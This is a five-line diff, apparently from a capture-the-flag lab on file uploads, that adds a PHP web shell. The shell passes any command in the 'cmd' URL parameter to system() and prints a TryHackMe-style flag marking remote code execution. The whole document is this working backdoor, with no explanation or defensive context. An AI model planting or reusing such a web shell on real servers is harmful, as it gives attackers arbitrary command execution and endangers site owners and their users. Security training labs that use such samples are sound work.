@@ -1,0 +1,5 @@
+<?php
+if (isset($_GET['cmd'])) {
+    system($_GET['cmd']);
+}
+echo "<!-- Flag: THM{file_upload_rce_achieved} -->";
